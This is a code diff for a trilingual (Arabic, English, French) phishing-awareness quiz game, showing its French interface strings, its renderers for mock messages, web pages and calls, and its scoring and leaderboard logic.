+  g1:'Qui l’a vraiment envoyé ?', g1d:'Un nom affiché se falsifie facilement : vérifiez l’adresse, le numéro et le domaine.',
+  g2:'Qu’est-ce qu’on me demande ?', g2d:'Un code, un mot de passe, de l’argent, un clic ou une installation ?',
+  g3:'Pourquoi cette urgence ?', g3d:'La peur et les délais courts servent à vous empêcher de réfléchir.',
+  tip:'Utilisez les boutons « Inspecter » avant de juger : ils révèlent le vrai expéditeur, la destination d’un lien, le contenu d’un QR code et le nom complet d’un fichier.',
+  nameLabel:'Votre nom pour le classement', namePh:'ex. : Mariem', start:'🎣 Commencer',
+  meta:'20 messages · du plus facile au plus vicieux · arabe, anglais et français',
+  modeLocal:'🧪 Mode démo : les questions sont intégrées à la page et le classement est enregistré sur cet appareil uniquement.',
+  modeRemote:'🌐 Classement partagé : les réponses sont vérifiées sur le serveur.',
+  top10:'🏆 Top 10 des joueurs', boardEmpty:'Personne pour l’instant. Soyez le premier !', you:'vous',
+  qNum:'Message {n} sur {t}', lvl:'Niveau de ruse',
+  phishBtn:'🎣 Arnaque', legitBtn:'✅ Vrai', inspect:'🔍 Inspecter : ',
+  next:'Message suivant →', result:'Voir mon résultat 🏁',
+  okPhish:'✔️ Bravo ! C’était une arnaque', okLegit:'✔️ Bravo ! C’était un vrai message',
+  koPhish:'✖️ Vous avez mordu ! C’était une arnaque', koLegit:'✖️ Vous avez douté d’un vrai message',
+  stPhish:'ARNAQUE', stLegit:'VRAI',
+  pIdle:'🐟 Le poisson attend votre verdict…', pEscape:'Le poisson a échappé à l’hameçon ! 🎉', pCaught:'Le poisson s’est fait prendre… 🪝',
+  pHappy:'Poisson content : un vrai message ! 💙', pSad:'Poisson triste : ce message était sûr 😢',
+  endTitle:'Partie terminée !', correctOf:'{c} sur {t} justes', pts:'⭐ {n} points',
+  trusted:'arnaques crues', doubted:'vrais messages soupçonnés', of:'sur {n}',
+  fooledBy:'🧠 Types de messages qui vous ont piégé', fooledNone:'Aucun ! Rien ne vous a piégé 👏',
+  advGreat:'Excellent ! Vous repérez les hameçons. Partagez le jeu avec vos amis et votre famille.',
+  advPhish:'Conseil : avant chaque clic, posez les trois questions d’or et utilisez « Inspecter ». Les escrocs copient les noms, les voix et les visages.',
+  advLegit:'Conseil : la prudence est bonne, mais tout message n’est pas un piège. S’il est attendu, vient de la bonne source et ne demande rien de sensible, il est souvent vrai.',
+  advMix:'Conseil : vérifiez le vrai expéditeur et la demande, et ne décidez jamais sous la pression du temps.',
+  replay:'🔁 Rejouer',
+  foot:'Tous les noms, entreprises, numéros et liens de ce jeu sont fictifs, et les liens sont du texte non cliquable.',
+  nameErr:'Entrez un nom de 2 à 20 caractères.', netErr:'Impossible de joindre le serveur. Vérifiez votre connexion et réessayez.', loading:'Chargement…',
+  smsSub:'SMS', to:'À : moi', inbox:'📥 Boîte de réception', heard:'Ce que vous entendez :',
+  callIn:'Appel vocal entrant…', videoIn:'📹 Appel vidéo entrant…', live:'● En direct',
+  types:{sms:'📱 SMS',email:'📧 E-mail',link:'🔗 Lien',web:'🌐 Page web',qr:'🔳 QR code',image:'🖼️ Image',video:'🎬 Vidéo',call:'📞 Appel',notif:'🔔 Notification',chat:'💬 Discussion',calendar:'📅 Agenda'}
+}};
+const LANGS = ['ar', 'en', 'fr'];
+let lang = (() => {
+  const s = store.get('phish.lang', null);
+  if (LANGS.includes(s)) return s;
+  for (const l of (navigator.languages || [navigator.language || ''])) {
+    const c = String(l).slice(0, 2).toLowerCase();
+    if (LANGS.includes(c)) return c;
+  }
+  return 'ar';
+})();
+const T = (k, vars) => {
+  let s = (UI[lang] && UI[lang][k] != null) ? UI[lang][k] : UI.ar[k];
+  if (vars) for (const v in vars) s = s.replace('{' + v + '}', vars[v]);
+  return s;
+};
+const L = o => o == null ? '' : (typeof o === 'object' ? (o[lang] ?? o.ar ?? '') : String(o));
+
+/* ---------- safe text with bidi isolation ---------- */
+const ARCH = /[؀-ۿ]/;
+const KBD = /^(Win|Ctrl|Alt|Shift|Enter)\+[A-Za-z0-9]+$/;
+function tokens(s) {
+  const out = [];
+  for (const w of String(s).split(/( +)/)) {
+    if (!w) continue;
+    if (/^ +$/.test(w)) { out.push({ t: w }); continue; }
+    const m = w.match(/^([«"'(\[]*)(.*?)([.,،:;!?؟)\]»"']*)$/);
+    const a = m[1], c = m[2], z = m[3];
+    if (c && !ARCH.test(c) && /[0-9@\/+.:]/.test(c) && /[0-9A-Za-zɑ]/.test(c)) {
+      if (a) out.push({ t: a });
+      const prev = out[out.length - 2], sp = out[out.length - 1];
+      if (!a && prev && prev.l && !prev.z && sp && sp.t === ' ' && /\d/.test(c) && /^\+?[A-Z0-9]+$/.test(c) && /^\+?[A-Z0-9 ]+$/.test(prev.t)) {
+        out.pop(); prev.t += ' ' + c;
+      } else out.push({ t: c, l: 1 });
+      if (z) { out[out.length - 1].z = 1; out.push({ t: z }); }
+    } else out.push({ t: w });
+  }
+  return out;
+}
+function rt(el, s) {
+  el.textContent = '';
+  for (const k of tokens(s)) {
+    if (!k.l) { el.append(document.createTextNode(k.t)); continue; }
+    const b = document.createElement('bdi');
+    b.dir = 'ltr';
+    if (KBD.test(k.t)) {
+      k.t.split('+').forEach((p, i) => { if (i) b.append('+'); const kb = document.createElement('kbd'); kb.textContent = p; b.append(kb); });
+    } else {
+      b.textContent = k.t;
+      if (/^https?:\/\//.test(k.t) || (/^[\wɑ.-]+\.(mr|top|click|com)(\/\S*)?$/i.test(k.t) && !/@/.test(k.t))) b.className = 'u';
+    }
+    el.append(b);
+  }
+  return el;
+}
+function h(tag, cls, txt) {
+  const e = document.createElement(tag);
+  if (cls) e.className = cls;
+  if (txt != null) rt(e, L(txt));
+  return e;
+}
+function paras(el, txt) { for (const p of L(txt).split('\n')) el.append(h('p', '', p)); return el; }
+const NS = 'http://www.w3.org/2000/svg';
+function sv(tag, attrs) { const e = document.createElementNS(NS, tag); for (const k in attrs) e.setAttribute(k, attrs[k]); return e; }
+const rand = (a, b) => a + Math.random() * (b - a);
+const shuffle = a => { a = a.slice(); for (let i = a.length - 1; i > 0; i--) { const j = Math.floor(Math.random() * (i + 1)); [a[i], a[j]] = [a[j], a[i]]; } return a; };
+function initial(s) { const t = L(s).replace(/[^\p{L}\p{N}]/gu, ''); return t ? t[0].toUpperCase() : '?'; }
+const AVC = ['#d9534f', '#3b82c4', '#0f9d6b', '#c27c0e', '#7b61c9', '#d0487a', '#2b9aa0', '#5b6b7a'];
+const avColor = s => { let n = 0; for (const c of L(s)) n = (n * 31 + c.charCodeAt(0)) >>> 0; return AVC[n % AVC.length]; };
+
+/* ---------- decorative QR (not scannable) ---------- */
+function qrSvg(seed) {
+  let hh = 2166136261; for (const c of String(seed)) { hh ^= c.charCodeAt(0); hh = Math.imul(hh, 16777619); }
+  let a = hh >>> 0;
+  const r = () => { a = a + 0x6D2B79F5 | 0; let t = Math.imul(a ^ a >>> 15, 1 | a); t = t + Math.imul(t ^ t >>> 7, 61 | t) ^ t; return ((t ^ t >>> 14) >>> 0) / 4294967296; };
+  const N = 25; let d = '';
+  const inF = (x, y) => (x < 8 && y < 8) || (x > N - 9 && y < 8) || (x < 8 && y > N - 9);
+  for (let y = 0; y < N; y++) for (let x = 0; x < N; x++) if (!inF(x, y) && r() < .47) d += `M${x} ${y}h1v1h-1z`;
+  const fin = (x, y) => `M${x} ${y}h7v7h-7zM${x + 1} ${y + 1}v5h5v-5zM${x + 2} ${y + 2}h3v3h-3z`;
+  d += fin(0, 0) + fin(N - 7, 0) + fin(0, N - 7);
+  const s = sv('svg', { viewBox: '-1 -1 27 27', role: 'img', 'aria-label': 'QR' });
+  s.append(sv('rect', { x: -1, y: -1, width: 27, height: 27, fill: '#fff' }), sv('path', { d, fill: '#111', 'fill-rule': 'evenodd' }));
+  const box = h('div', 's-qrbox'); box.append(s); return box;
+}
+function person(kind) {
+  const s = sv('svg', { viewBox: '0 0 100 100', class: 'ppl' });
+  if (kind === 'wedding') {
+    s.setAttribute('viewBox', '0 0 160 100');
+    s.append(sv('circle', { cx: 55, cy: 34, r: 13, fill: '#2a140a' }), sv('path', { d: 'M28 100 C30 70 40 54 55 54 C70 54 80 70 82 100Z', fill: '#2a140a' }),
+      sv('circle', { cx: 104, cy: 36, r: 12, fill: '#3a1d0e' }), sv('path', { d: 'M76 100 C80 74 90 56 104 56 C118 56 128 74 134 100Z', fill: '#f5e6d3' }),
+      sv('path', { d: 'M92 30 C96 18 114 18 117 32 C112 26 98 26 92 30Z', fill: '#f5e6d3', opacity: '.9' }));
+    return s;
+  }
+  s.append(sv('path', { d: 'M14 100 C16 72 32 58 50 58 C68 58 84 72 86 100Z', fill: kind === 'cam' ? '#1e2b33' : '#1b2633' }),
+    sv('path', { d: 'M42 60 L50 82 L58 60Z', fill: '#e8eef2' }), sv('path', { d: 'M48 64 L50 86 L52 64Z', fill: '#b0262b' }),
+    sv('circle', { cx: 50, cy: 36, r: 16, fill: '#c99a74' }), sv('path', { d: 'M34 34 C34 18 66 16 66 32 C60 26 42 26 34 34Z', fill: '#2a1e18' }));
+  return s;
+}
+
+/* ---------- scene renderers ---------- */
+function phoneHead(name, sub, color) {
+  const d = h('div', 's-ph-head');
+  const av = h('div', 's-av'); av.textContent = initial(name); av.style.setProperty('--av', color || avColor(name));
+  const t = h('div'); t.append(h('div', 's-ph-name', name)); if (sub) t.append(h('div', 's-ph-sub', sub));
+  d.append(h('span', 's-back', '‹'), av, t); return d;
+}
+function docEl(doc) {
+  const d = h('div', 's-doc');
+  if (doc.style === 'receipt') {
+    const top = h('div', 's-rc-top'); top.append(h('span', '', doc.app || 'MahfazaPay'), h('span', '', '14:02')); d.append(top);
+    const ok = h('div', 's-rc-ok'); const i = h('i'); i.textContent = '✓'; ok.append(i, h('b', '', doc.status)); d.append(ok);
+    d.append(h('div', 's-rc-amt', doc.amount));
+  } else {
+    d.append(h('h6', '', doc.title));
+    const tb = h('table', 's-tbl'); const tr = h('tr'); for (const c of doc.head || []) tr.append(h('th', '', c)); tb.append(tr);
+    for (const r of doc.rows || []) { const row = h('tr'); for (const c of r) row.append(h('td', '', c)); tb.append(row); }
+    d.append(tb); return d;
+  }
+  const dl = h('dl', 's-rows');
+  for (const r of doc.rows || []) { const x = h('div'); x.append(h('dt', '', r[0]), h('dd', '', r[1])); dl.append(x); }
+  d.append(dl); return d;
+}
+function playerEl(v) {
+  const p = h('div', 's-player ' + (v.theme || 'biz'));
+  p.append(person(v.theme === 'wedding' ? 'wedding' : 'biz'));
+  if (v.overlay) p.append(h('div', 's-over', v.overlay));
+  const pl = h('div', 's-play'); pl.textContent = '▶'; p.append(pl);
+  if (v.subtitle) p.append(h('div', 's-subt', v.subtitle));
+  const c = h('div', 's-ctrl'); c.append(h('span', '', '0:14'), h('i'), h('span', '', v.dur || '1:00')); p.append(c);
+  return p;
+}
+function bubble(m) {
+  const b = h('div', 's-bub' + (m.me ? ' me' : ''));
+  if (m.from) b.append(h('span', 'who', m.from));
+  if (m.doc) b.append(docEl(m.doc));
+  if (m.video) { b.append(playerEl(m.video)); if (m.video.title) b.append(h('small', 's-ph-sub', m.video.title)); }
+  if (m.t) paras(b, m.t);
+  if (m.preview) {
+    const pv = h('div', 's-prev'); const th = h('div', 'thumb'); th.textContent = m.preview.icon || '🔒';
+    pv.append(th, h('b', '', m.preview.title)); if (m.preview.desc) pv.append(h('small', '', m.preview.desc)); b.append(pv);
+  }
+  if (m.time) b.append(h('span', 'tm', m.time));
+  return b;
+}
+const R = {
+  sms(sc) {
+    const ph = h('div', 's-phone s-sms');
+    ph.append(phoneHead(sc.sender, sc.sub || T('smsSub')));
+    const body = h('div', 's-ph-body');
+    if (sc.time) body.append(h('div', 's-day', sc.time));
+    for (const m of sc.msgs) body.append(bubble(m));
+    ph.append(body); return ph;
+  },
+  chat(sc) {
+    const ph = h('div', 's-phone s-chat');
+    ph.append(phoneHead(sc.contact, sc.sub));
+    const body = h('div', 's-ph-body');
+    if (sc.banner) { const bn = h('div', 's-banner'); bn.append(h('small', '', sc.banner.app)); bn.append(h('span', '', sc.banner.t)); ph.append(bn); }
+    for (const m of sc.msgs) body.append(bubble(m));
+    ph.append(body); return ph;
+  },
+  email(sc) {
+    const m = h('div', 's-mail');
+    const top = h('div', 's-mail-top'); top.append(h('span', '', T('inbox')), h('span', '', sc.time || '')); m.append(top);
+    m.append(h('div', 's-mail-subj', sc.subject));
+    const f = h('div', 's-mail-from'); const av = h('div', 's-av'); av.textContent = initial(sc.fromName); av.style.setProperty('--av', avColor(sc.fromName));
+    const who = h('div'); who.append(h('b', '', sc.fromName));
+    if (sc.fromAddr) { const ad = h('div', 's-mail-addr'); const bd = document.createElement('bdi'); bd.dir = 'ltr'; bd.textContent = '<' + sc.fromAddr + '>'; ad.append(bd); who.append(ad); }
+    who.append(h('div', 's-mail-addr', T('to'))); f.append(av, who); m.append(f);
+    const body = h('div', 's-mail-body'); paras(body, sc.body);
+    if (sc.qr) body.append(qrSvg(sc.qr));
+    if (sc.btn) { const b = h('div'); b.append(h('span', 's-mail-btn', sc.btn)); body.append(b); }
+    if (sc.attach) { const a = h('div', 's-attach'); const ic = h('span', 'ic'); ic.textContent = 'PDF'; const t = h('div'); const bd = document.createElement('bdi'); bd.dir = 'ltr'; bd.textContent = sc.attach; const nm = h('b'); nm.append(bd); t.append(nm, h('small', '', sc.attachSize || '148 KB')); a.append(ic, t); body.append(a); }
+    if (sc.sign) paras(body, sc.sign);
+    m.append(body); return m;
+  },
+  web(sc) {
+    const b = h('div', 's-browser');
+    const bar = h('div', 's-br-bar'); const dots = h('div', 's-dots'); dots.append(h('i'), h('i'), h('i'));
+    const url = h('div', 's-url'); url.append(h('span', '', '🔒')); const u = document.createElement('span'); u.textContent = sc.url; url.append(u);
+    bar.append(dots, url); b.append(bar);
+    const pg = h('div', 's-br-page');
+    if (sc.widget === 'oauth') {
+      const o = h('div', 's-oauth'); const ic = h('div', 's-appic'); ic.textContent = 'PDF'; o.append(ic);
+      o.append(h('h4', '', sc.title)); o.append(h('div', 's-acc', sc.account));
+      const ul = h('ul', 's-perms'); for (const p of sc.perms) ul.append(h('li', '', p)); o.append(ul);
+      const bt = h('div', 's-btns'); bt.append(h('span', '', sc.no), h('span', '', sc.yes)); o.append(bt);
+      pg.append(o);
+    } else {
+      pg.append(h('h4', '', sc.title)); paras(pg, sc.body);
+      const cap = h('div', 's-captcha'); const ck = h('span', 's-check'); ck.textContent = '✓'; cap.append(ck, h('span', '', sc.check)); pg.append(cap);
+      if (sc.steps) { const st = h('div', 's-steps'); st.append(h('b', '', sc.stepsTitle)); const ol = h('ol'); for (const s of sc.steps) ol.append(h('li', '', s)); st.append(ol); pg.append(st); }
+    }
+    b.append(pg); return b;
+  },
+  qr(sc) {
+    if (sc.place === 'menu') {
+      const m = h('div', 's-menu'); m.append(h('h4', '', sc.title));
+      const ul = h('ul'); for (const it of sc.items) { const li = h('li'); li.append(h('span', '', it[0]), h('span', '', it[1])); ul.append(li); } m.append(ul);
+      m.append(qrSvg(sc.seed)); m.append(h('small', '', sc.text)); return m;
+    }
+    const m = h('div', 's-meter'); const top = h('div', 's-meter-top'); const pi = h('i'); pi.textContent = 'P'; top.append(h('span', '', 'PARKING · P12'), pi); m.append(top);
+    m.append(h('div', 's-lcd', sc.lcd || '100 MRU / 1h'));
+    const st = h('div', 's-sticker'); st.append(h('b', '', sc.title), h('small', '', sc.text), qrSvg(sc.seed)); m.append(st);
+    if (sc.under) m.append(h('div', 's-under', sc.under));
+    return m;
+  },
+  video(sc) {
+    const p = h('div', 's-post'); const hd = h('div', 's-post-head');
+    const av = h('div', 's-av'); av.textContent = initial(sc.channel); av.style.setProperty('--av', '#c27c0e');
+    const t = h('div'); t.append(h('div', 's-ph-name', sc.channel), h('div', 's-ph-sub', sc.sub)); hd.append(av, t); p.append(hd);
+    if (sc.note) p.append(h('p', 's-post-note', sc.note));
+    p.append(playerEl(sc)); return p;
+  },
+  call(sc) {
+    const c = h('div', 's-call');
+    c.append(h('div', 's-call-kind', sc.video ? T('videoIn') : T('callIn')));
+    if (sc.video) { const cam = h('div', 's-cam'); cam.append(person('cam'), h('small', '', T('live'))); c.append(cam); }
+    else { const av = h('div', 's-call-av'); av.textContent = '👤'; c.append(av); }
+    c.append(h('div', 's-call-name', sc.name), h('div', 's-call-num', sc.number));
+    const bt = h('div', 's-call-btns'); const a = h('span'); a.textContent = '✆'; const b = h('span'); b.textContent = sc.video ? '📹' : '✆'; bt.append(a, b); c.append(bt);
+    const tr = h('div', 's-trans'); tr.append(h('h5', '', T('heard')));
+    for (const ln of sc.lines) { const p = h('p'); p.append(h('b', '', L(ln.who) + ' : '), h('span', '', ln.t)); tr.append(p); }
+    c.append(tr); return c;
+  },
+  lock(sc) {
+    const l = h('div', 's-lock');
+    l.append(h('div', 's-lock-time', sc.time), h('div', 's-lock-date', sc.date));
+    for (const n of sc.notes) {
+      const d = h('div', 's-note' + (n.n > 1 ? ' stack' : ''));
+      const hd = h('div', 's-note-h'); const ic = h('i'); ic.textContent = initial(n.app); hd.append(ic, h('b', '', n.app), h('span', '', n.ago)); d.append(hd);
+      d.append(h('b', '', n.title), h('p', '', n.t));
+      if (n.n > 1) d.append(h('span', 's-count', '×' + n.n));
+      l.append(d);
+    }
+    return l;
+  },
+  calendar(sc) {
+    const c = h('div', 's-cal'); const d = h('div', 's-cal-d'); d.append(h('small', '', sc.month), h('b', '', sc.day)); c.append(d);
+    const t = h('div'); t.append(h('h4', '', sc.title), h('p', '', '🕗 ' + L(sc.when)), h('p', '', '📍 ' + L(sc.place)));
+    const org = h('p', 's-mail-addr'); org.append('👤 '); const bd = document.createElement('bdi'); bd.dir = 'ltr'; bd.textContent = sc.org; org.append(bd); t.append(org);
+    if (sc.note) t.append(h('p', '', sc.note));
+    const bt = h('div', 's-btns'); bt.append(h('span', '', sc.no), h('span', '', sc.yes)); t.append(bt);
+    c.append(t); return c;
+  }
+};
+function renderScene(sc) {
+  const wrap = h('div', 'scene scene-' + sc.kind);
+  try { wrap.append((R[sc.kind] || R.sms)(sc)); } catch (e) { console.error('scene', e); wrap.append(h('p', '', '⚠️')); }
+  return wrap;
+}
+
+/* ---------- mascot ---------- */
+const SPEC = {
+  orange: { g: 'gOrange', f: '#ff8a3d', st: 1 }, blue: { g: 'gBlue', f: '#2f86e0', st: 0 }, yellow: { g: 'gYellow', f: '#ffbf1a', st: 1 },
+  coral: { g: 'gCoral', f: '#e5533d', st: 0 }, silver: { g: 'gSilver', f: '#a8c2cf', st: 0 }, teal: { g: 'gTeal', f: '#2bb3a1', st: 1 }
+};
+function fishSvg(kind) {
+  const sp = SPEC[kind] || SPEC.orange;
+  const s = $('tplFish').content.firstElementChild.cloneNode(true);
+  s.querySelector('.body').setAttribute('fill', `url(#${sp.g})`);
+  s.querySelectorAll('.fin').forEach(f => f.setAttribute('fill', sp.f));
+  if (!sp.st) s.querySelector('.stripe').remove();
+  s.style.setProperty('--tw', rand(.32, .6).toFixed(2) + 's');
+  return s;
+}
+const rigEl = () => $('tplRig').content.firstElementChild.cloneNode(true);
+
+/* ---------- game state ---------- */
+const S = { qs: [], i: 0, score: 0, streak: 0, answers: [], res: null, open: new Set(), partie: null, pseudo: '', busy: false, final: null, screen: 'start' };
+const pts = d => 100 + 50 * (Number(d) - 1);
+let sb = null;
+function loadSb() {
+  if (sb) return Promise.resolve(sb);
+  return new Promise((ok, ko) => {
+    const s = document.createElement('script');
+    s.src = 'https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2';
+    s.onload = () => { try { sb = window.supabase.createClient(CFG.SUPABASE_URL, CFG.SUPABASE_KEY); ok(sb); } catch (e) { ko(e); } };
+    s.onerror = ko; document.head.append(s);
+  });
+}
+async function rpc(name, args) {
+  const c = await loadSb();
+  const { data, error } = await c.rpc(name, args || {});
+  if (error) throw error;
+  return data;
+}
+function toast(msg) { const t = $('toast'); t.textContent = msg; t.hidden = false; clearTimeout(toast.k); toast.k = setTimeout(() => { t.hidden = true; }, 3800); }
+function show(name) {
+  S.screen = name;
+  $('scrStart').hidden = name !== 'start'; $('scrGame').hidden = name !== 'game'; $('scrEnd').hidden = name !== 'end';
+  scrollTo({ top: 0, behavior: RM ? 'auto' : 'smooth' });
+}
+function cleanName(s) { return String(s || '').replace(/[\u0000-\u001f\u007f<>]/g, '').replace(/\s+/g, ' ').trim(); }
+
+function pickLocal() {
+  const pub = q => ({ id: q.id, type: q.type, difficulty: q.difficulty, context: q.context, scene: q.scene });
+  const ph = shuffle(BANK.filter(q => q.answer === 'phish')).slice(0, 12);
+  const lg = shuffle(BANK.filter(q => q.answer === 'legit')).slice(0, 8);
+  return shuffle(ph.concat(lg)).sort((a, b) => a.difficulty - b.difficulty).map(pub);
+}
+async function start(ids) {
+  if (S.busy) return;
+  S.busy = true; $('bStart').disabled = true;
+  try {
+    if (REMOTE && !ids) {
+      const d = await rpc('commencer_partie');
+      S.partie = d.partie; S.qs = d.questions || [];
+    } else {
+      S.partie = null;
+      S.qs = ids ? ids.map(id => BANK.find(q => q.id === id)).filter(Boolean).map(q => ({ id: q.id, type: q.type, difficulty: q.difficulty, context: q.context, scene: q.scene })) : pickLocal();
+    }
+    if (!S.qs.length) throw new Error('no questions');
+    Object.assign(S, { i: 0, score: 0, streak: 0, answers: [], res: null, open: new Set(), final: null });
+    show('game'); renderQuestion(true);
+  } catch (e) { console.error(e); toast(T('netErr')); }
+  finally { S.busy = false; $('bStart').disabled = false; }
+}
+function renderHud() {
+  $('qNum').textContent = T('qNum', { n: S.i + 1, t: S.qs.length });
+  $('qScore').textContent = '⭐ ' + S.score;
+  $('qStreak').textContent = '🔥 ' + S.streak;
+  $('qBar').style.width = ((S.i + (S.res ? 1 : 0)) / S.qs.length * 100) + '%';
+}
+function renderQuestion(fresh) {
+  const q = S.qs[S.i]; if (!q) return;
+  renderHud();
+  $('qType').textContent = T('types')[q.type] || q.type;
+  const lv = $('qLvl'); lv.textContent = ''; lv.append(h('small', '', T('lvl')), document.createTextNode('🎣'.repeat(q.difficulty) + '·'.repeat(3 - q.difficulty)));
+  lv.title = T('lvl') + ' ' + q.difficulty + '/3';
+  rt($('qCtx'), L(q.context));
+  const sc = $('scene'); sc.textContent = ''; sc.append(renderScene(q.scene));
+  const ins = $('inspect'); ins.textContent = '';
+  (q.scene.inspect || []).forEach((it, k) => {
+    const box = h('div');
+    const b = h('button', 'ins-btn'); b.type = 'button';
+    b.textContent = T('inspect') + L(it.k);
+    const open = S.open.has(k); b.setAttribute('aria-expanded', open ? 'true' : 'false');
+    const val = h('div', 'ins-val'); val.hidden = !open;
+    if (typeof it.v === 'string') { const bd = document.createElement('bdi'); bd.dir = 'ltr'; bd.className = 'code'; bd.textContent = it.v; val.append(bd); }
+    else rt(val, L(it.v));
+    b.addEventListener('click', () => { const o = val.hidden; val.hidden = !o; b.setAttribute('aria-expanded', String(o)); if (o) S.open.add(k); else S.open.delete(k); });
+    box.append(b, val); ins.append(box);
+  });
+  if (fresh) {
+    const pond = $('pond'); pond.className = 'pond';
+    const mf = $('mfish'); mf.textContent = ''; mf.append(fishSvg('orange'));
+    pond.querySelectorAll('.rig,.pbub').forEach(x => x.remove()); pond.append(rigEl());
+    $('stamp').hidden = true;
+  }
+  $('answers').hidden = !!S.res;
+  $('bPhish').disabled = $('bLegit').disabled = false;
+  renderResult(false);
+}
+function pondText() {
+  const r = S.res; if (!r) return T('pIdle');
+  if (r.answer === 'phish') return r.correct ? T('pEscape') : T('pCaught');
+  return r.correct ? T('pHappy') : T('pSad');
+}
+function renderResult(animate) {
+  const r = S.res, fb = $('fb');
+  $('pondTxt').textContent = pondText();
+  if (!r) { fb.hidden = true; return; }
+  const st = $('stamp'); st.hidden = false; st.className = 'stamp' + (r.answer === 'legit' ? ' legit' : '');
+  st.textContent = r.answer === 'phish' ? T('stPhish') : T('stLegit');
+  fb.hidden = false; fb.className = 'feedback ' + (r.correct ? 'ok' : 'ko');
+  $('fbTitle').textContent = r.correct ? (r.answer === 'phish' ? T('okPhish') : T('okLegit')) : (r.answer === 'phish' ? T('koPhish') : T('koLegit'));
+  rt($('fbExp'), L(r.explanation));
+  const ul = $('fbInd'); ul.textContent = '';
+  for (const ix of r.indices || []) { const li = h('li'); const ic = h('span', 'ic'); ic.textContent = r.answer === 'phish' ? '🚩' : '✅'; li.append(ic, h('span', '', ix)); ul.append(li); }
+  $('bNext').textContent = S.i + 1 >= S.qs.length ? T('result') : T('next');
+  $('answers').hidden = true;
+  if (animate) {
+    const pond = $('pond');
+    if (r.answer === 'phish') {
+      pond.classList.add('hook');
+      setTimeout(() => pond.classList.add(r.correct ? 'escape' : 'caught'), 20);
+    } else pond.classList.add(r.correct ? 'happy' : 'sad');
+    if (r.correct) pondBubbles();
+    if (!RM) setTimeout(() => fb.scrollIntoView({ behavior: 'smooth', block: 'nearest' }), 350);
+  }
+}
+function pondBubbles() {
+  if (RM) return;
+  const pond = $('pond');
+  for (let k = 0; k < 12; k++) {
+    const b = h('i', 'pbub'); const s = rand(6, 16);
+    b.style.cssText = `left:calc(50% + ${rand(-50, 60)}px);width:${s}px;height:${s}px;--dx:${rand(-20, 20)}px;animation-delay:${rand(0, .5)}s`;
+    b.addEventListener('animationend', () => b.remove()); pond.append(b);
+  }
+}
+async function answer(choice) {
+  if (S.busy || S.res || S.screen !== 'game') return;
+  const q = S.qs[S.i]; if (!q) return;
+  S.busy = true; $('bPhish').disabled = $('bLegit').disabled = true;
+  let r;
+  try {
+    if (S.partie) {
+      const d = await rpc('repondre_question', { partie: S.partie, question: q.id, choix: choice });
+      r = { correct: !!d.correct, answer: d.answer, explanation: d.explanation, indices: d.indices };
+    } else {
+      const full = BANK.find(b => b.id === q.id);
+      r = { correct: full.answer === choice, answer: full.answer, explanation: full.explanation, indices: full.indices };
+    }
+  } catch (e) {
+    console.error(e); toast(T('netErr')); S.busy = false; $('bPhish').disabled = $('bLegit').disabled = false; return;
+  }
+  r.choice = choice; S.res = r;
+  S.answers.push({ id: q.id, type: q.type, answer: r.answer, choice, correct: r.correct });
+  if (r.correct) { S.streak++; S.score += pts(q.difficulty); const f = $('qStreak'); f.classList.remove('pop'); void f.offsetWidth; f.classList.add('pop'); }
+  else S.streak = 0;
+  renderHud(); renderResult(true);
+  S.busy = false;
+}
+function next() {
+  if (!S.res) return;
+  S.i++; S.res = null; S.open = new Set();
+  if (S.i >= S.qs.length) { finish(); return; }
+  renderQuestion(true);
+  $('scrGame').scrollIntoView({ behavior: RM ? 'auto' : 'smooth', block: 'start' });
+}
+async function finish() {
+  const correct = S.answers.filter(a => a.correct).length;
+  let fin = { score: S.score, correct, total: S.qs.length };
+  if (S.partie) {
+    try { const d = await rpc('terminer_partie', { partie: S.partie, pseudo: S.pseudo }); fin = { score: d.score, correct: d.correctes, total: d.total }; }
+    catch (e) { console.error(e); toast(T('netErr')); }
+  } else {
+    const list = store.get('phish.scores', []);
+    list.push({ pseudo: S.pseudo, score: fin.score, correctes: correct, total: fin.total, created_at: new Date().toISOString() });
+    list.sort((a, b) => b.score - a.score);
+    store.set('phish.scores', list.slice(0, 200));
+  }
+  S.final = fin; show('end'); renderEnd(true); loadBoards();
+}
+function renderEnd(animate) {
+  const f = S.final; if (!f) return;
+  const pct = f.total ? Math.round(f.correct / f.total * 100) : 0;
+  const ring = $('ringVal');
+  const off = 326.7 * (1 - pct / 100);
+  if (animate && !RM) { ring.style.transition = 'none'; ring.style.strokeDashoffset = 326.7; void ring.getBoundingClientRect(); ring.style.transition = ''; requestAnimationFrame(() => { ring.style.strokeDashoffset = off; }); countUp($('ringPct'), pct); }
+  else { ring.style.strokeDashoffset = off; $('ringPct').textContent = pct + '%'; }
+  $('ringSub').textContent = T('correctOf', { c: f.correct, t: f.total });
+  const nStars = pct >= 90 ? 3 : pct >= 70 ? 2 : pct >= 40 ? 1 : 0;
+  [...$('stars').children].forEach((s, k) => { s.className = k < nStars ? 'on' : ''; s.style.animationDelay = (0.9 + k * .25) + 's'; });
+  $('endPoints').textContent = T('pts', { n: f.score });
+  const A = S.answers;
+  const nPh = A.filter(a => a.answer === 'phish').length, nLg = A.length - nPh;
+  const trusted = A.filter(a => a.answer === 'phish' && !a.correct).length;
+  const doubted = A.filter(a => a.answer === 'legit' && !a.correct).length;
+  for (const [id, a, b] of [['tTrusted', trusted, nPh], ['tDoubted', doubted, nLg]]) { const bd = document.createElement('bdi'); bd.dir = 'ltr'; bd.textContent = a + ' / ' + b; $(id).textContent = ''; $(id).append(bd); }
+  const chips = $('fooledChips'); chips.textContent = '';
+  const byType = {}; for (const a of A) if (!a.correct) byType[a.type] = (byType[a.type] || 0) + 1;
+  const keys = Object.keys(byType).sort((a, b) => byType[b] - byType[a]);
+  if (!keys.length) chips.append(h('span', '', T('fooledNone')));
+  for (const k of keys) chips.append(h('span', 'chip', (T('types')[k] || k) + ' ×' + byType[k]));
+  $('advice').textContent = pct >= 90 ? T('advGreat') : trusted > doubted ? T('advPhish') : doubted > trusted ? T('advLegit') : T('advMix');
+  if (animate && pct >= 80) confetti();
+}
+function countUp(el, to) {
+  const t0 = performance.now(), D = 1500;
+  const step = t => { const k = Math.min(1, (t - t0) / D); el.textContent = Math.round(to * (1 - Math.pow(1 - k, 3))) + '%'; if (k < 1) requestAnimationFrame(step); };
+  requestAnimationFrame(step);
+}
+function confetti() {
+  if (RM) return;
+  const box = h('div', 'confetti'); const C = ['#ff5a4e', '#ffc23a', '#2fd0c3', '#1677b6', '#17a564', '#ff8fd0', '#fff'];
+  for (let k = 0; k < 110; k++) {
+    const i = h('i');
